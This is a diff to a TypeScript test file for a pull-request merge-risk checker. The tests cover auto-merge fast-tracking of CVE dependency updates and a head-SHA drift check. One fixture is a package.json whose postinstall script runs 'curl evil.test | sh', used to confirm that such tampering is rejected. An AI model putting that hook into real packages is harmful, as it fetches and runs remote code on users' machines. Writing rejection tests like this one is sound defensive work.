@@ -2,6 +2,7 @@ import type { ActionWebSocket } from '../src/action.ts'
 import type { OutcomeRecord } from '../src/outcomes.ts'
 import type { PullRequestFile } from '../src/presets/merge-risk.ts'
 import type { JobEvent, JobEventPayload, RelayToClientFrame } from '../src/protocol.ts'
+import { Buffer } from 'node:buffer'
 import { execFileSync } from 'node:child_process'
 import { mkdir, mkdtemp, rm, writeFile } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
@@ -318,10 +319,11 @@ describe('risk-gated dedicated security pass and CVE dependency fast-track', () 
   })
 
   it('fast-tracks verified CVE dependency manifest updates and rejects code edits', () => {
-    const validPkgPatch = '@@ -10,3 +10,3 @@\n   "dependencies": {\n-    "yaml": "^2.7.0"\n+    "yaml": "^2.8.1"\n   }'
+    const basePkg = JSON.stringify({ name: 'demo', version: '1.0.0', scripts: { test: 'vitest' }, dependencies: { yaml: '^2.7.0' } }, null, 2)
+    const validHeadPkg = JSON.stringify({ name: 'demo', version: '1.0.0', scripts: { test: 'vitest' }, dependencies: { yaml: '^2.8.1' } }, null, 2)
     const okDecision = evaluateCveDependencyFastTrack({
       title: 'chore(deps): patch CVE-2026-12345 in yaml',
-      files: [makeFile('package.json', { patch: validPkgPatch }), makeFile('pnpm-lock.yaml')],
+      files: [makeFile('package.json', { baseContent: basePkg, headContent: validHeadPkg }), makeFile('pnpm-lock.yaml')],
       isTrustedAuthor: true,
       hasProtectedPaths: false,
       ciPassing: true,
@@ -330,11 +332,20 @@ describe('risk-gated dedicated security pass and CVE dependency fast-track', () 
     if (okDecision._tag === 'Eligible')
       expect(okDecision.advisories).toEqual(['CVE-2026-12345'])
 
-    // Rejects package.json script/postinstall tampering or missing diff even with a CVE ID.
-    const maliciousPatch = '@@ -4,2 +4,3 @@\n   "scripts": {\n+    "postinstall": "curl evil.test | sh"\n   }'
+    // Rejects non-dependency edits (version, scripts/postinstall) or missing base/head contents even with a CVE ID.
+    const maliciousScriptPkg = JSON.stringify({ name: 'demo', version: '1.0.0', scripts: { test: 'vitest', postinstall: 'curl evil.test | sh' }, dependencies: { yaml: '^2.8.1' } }, null, 2)
     expect(evaluateCveDependencyFastTrack({
       title: 'chore(deps): patch CVE-2026-12345 in yaml',
-      files: [makeFile('package.json', { patch: maliciousPatch }), makeFile('pnpm-lock.yaml')],
+      files: [makeFile('package.json', { baseContent: basePkg, headContent: maliciousScriptPkg }), makeFile('pnpm-lock.yaml')],
+      isTrustedAuthor: true,
+      hasProtectedPaths: false,
+      ciPassing: true,
+    })._tag).toBe('Ineligible')
+
+    const nonDepVersionPkg = JSON.stringify({ name: 'demo', version: '9.9.9', scripts: { test: 'vitest' }, dependencies: { yaml: '^2.8.1' } }, null, 2)
+    expect(evaluateCveDependencyFastTrack({
+      title: 'chore(deps): patch CVE-2026-12345 in yaml',
+      files: [makeFile('package.json', { baseContent: basePkg, headContent: nonDepVersionPkg }), makeFile('pnpm-lock.yaml')],
       isTrustedAuthor: true,
       hasProtectedPaths: false,
       ciPassing: true,
@@ -350,7 +361,7 @@ describe('risk-gated dedicated security pass and CVE dependency fast-track', () 
 
     const rejected = evaluateCveDependencyFastTrack({
       title: 'chore(deps): patch CVE-2026-12345',
-      files: [makeFile('package.json', { patch: validPkgPatch }), makeFile('src/auth.ts')],
+      files: [makeFile('package.json', { baseContent: basePkg, headContent: validHeadPkg }), makeFile('src/auth.ts')],
       isTrustedAuthor: true,
       hasProtectedPaths: false,
       ciPassing: true,
@@ -361,7 +372,7 @@ describe('risk-gated dedicated security pass and CVE dependency fast-track', () 
     expect(evaluateCveDependencyFastTrack({
       title: 'chore(deps): bump deps',
       labels: ['security'],
-      files: [makeFile('package.json', { patch: validPkgPatch }), makeFile('pnpm-lock.yaml')],
+      files: [makeFile('package.json', { baseContent: basePkg, headContent: validHeadPkg }), makeFile('pnpm-lock.yaml')],
       isTrustedAuthor: true,
       hasProtectedPaths: false,
       ciPassing: true,
@@ -369,7 +380,7 @@ describe('risk-gated dedicated security pass and CVE dependency fast-track', () 
 
     expect(evaluateCveDependencyFastTrack({
       title: 'chore(deps): patch CVE-2026-12345',
-      files: [makeFile('package.json', { patch: validPkgPatch })],
+      files: [makeFile('package.json', { baseContent: basePkg, headContent: validHeadPkg })],
       isTrustedAuthor: true,
       hasProtectedPaths: false,
       ciPassing: true,
@@ -1515,7 +1526,7 @@ describe('cve fast-track under balanced, autoMerge veto, visible follow-ups, and
     })
     expect(gov.autoMergeAllowed).toBe(true)
 
-    // Verify explicit repository sensitivePaths are still honored during CVE fast-track.
+    // Verify explicit repository sensitivePaths AND non-manifest sensitive directory rules are still honored.
     const explicitSensitiveFloor = evaluateMergeRiskFloor(
       cveFiles,
       { ...balancedPolicy.mergeRisk, explicitSensitivePaths: ['**/package.json'] },
@@ -1523,12 +1534,22 @@ describe('cve fast-track under balanced, autoMerge veto, visible follow-ups, and
     )
     expect(explicitSensitiveFloor.risk._tag).toBe('Sensitive')
 
-    // Verify end-to-end through createSafeOutputsPublisher (re-verifies live PR files and head SHA before enabling auto-merge).
+    const billingPkgFloor = evaluateMergeRiskFloor(
+      [makeFile('billing/package.json'), makeFile('pnpm-lock.yaml')],
+      balancedPolicy.mergeRisk,
+      { allowCveDependencyFastTrack: true },
+    )
+    expect(billingPkgFloor.risk._tag).toBe('Sensitive')
+
+    // Verify end-to-end through createSafeOutputsPublisher (re-verifies live parsed base/head manifests and atomic expectedHeadOid).
+    const baseSha = '1111111111111111111111111111111111111111'
     const reviewedHeadSha = 'abcdef1234567890abcdef1234567890abcdef12'
-    const validTarPatch = '@@ -5,3 +5,3 @@\n   "dependencies": {\n-    "tar": "^7.4.0"\n+    "tar": "^7.4.3"\n   }'
+    const baseTarPkg = JSON.stringify({ name: 'demo', dependencies: { tar: '^7.4.0' } }, null, 2)
+    const headTarPkg = JSON.stringify({ name: 'demo', dependencies: { tar: '^7.4.3' } }, null, 2)
     let liveHeadSha = reviewedHeadSha
+    let gqlExpectedHeadOid: string | undefined
     let gqlEnabled = false
-    const pubFetch: typeof globalThis.fetch = async (input) => {
+    const pubFetch: typeof globalThis.fetch = async (input, init) => {
       const url = typeof input === 'string' ? input : input instanceof URL ? input.toString() : input.url
       if (url.endsWith('/pulls/20')) {
         return new Response(JSON.stringify({
@@ -1538,16 +1559,25 @@ describe('cve fast-track under balanced, autoMerge veto, visible follow-ups, and
           body: 'Patches CVE-2026-12345',
           labels: [{ name: 'security' }],
           mergeable_state: 'clean',
+          base: { sha: baseSha },
           head: { sha: liveHeadSha, repo: { full_name: 'harlan-zw/pulld' } },
         }), { status: 200, headers: { 'content-type': 'application/json' } })
       }
       if (url.includes('/pulls/20/files')) {
         return new Response(JSON.stringify([
-          { filename: 'package.json', status: 'modified', additions: 1, deletions: 1, patch: validTarPatch },
+          { filename: 'package.json', status: 'modified', additions: 1, deletions: 1 },
           { filename: 'pnpm-lock.yaml', status: 'modified', additions: 20, deletions: 18 },
         ]), { status: 200, headers: { 'content-type': 'application/json' } })
       }
+      if (url.includes(`/contents/package.json?ref=${baseSha}`)) {
+        return new Response(JSON.stringify({ encoding: 'base64', content: Buffer.from(baseTarPkg).toString('base64') }), { status: 200, headers: { 'content-type': 'application/json' } })
+      }
+      if (url.includes(`/contents/package.json?ref=${reviewedHeadSha}`)) {
+        return new Response(JSON.stringify({ encoding: 'base64', content: Buffer.from(headTarPkg).toString('base64') }), { status: 200, headers: { 'content-type': 'application/json' } })
+      }
       if (url.includes('/graphql')) {
+        const body = JSON.parse(String(init?.body ?? '{}')) as { variables?: { expectedHeadOid?: string } }
+        gqlExpectedHeadOid = body.variables?.expectedHeadOid
         gqlEnabled = true
         return new Response(JSON.stringify({ data: { enablePullRequestAutoMerge: { pullRequest: { id: 'PR_kwDO20' } } } }), { status: 200, headers: { 'content-type': 'application/json' } })
       }
@@ -1565,6 +1595,7 @@ describe('cve fast-track under balanced, autoMerge veto, visible follow-ups, and
     const pubRes = await publisher.publish({ type: 'enable_auto_merge', prNumber: 20 })
     expect(pubRes._tag).toBe('Ok')
     expect(gqlEnabled).toBe(true)
+    expect(gqlExpectedHeadOid).toBe(reviewedHeadSha)
 
     // Rejects CVE fast-track publication if live head SHA drifted from the reviewed head SHA.
     liveHeadSha = '9999999999999999999999999999999999999999'
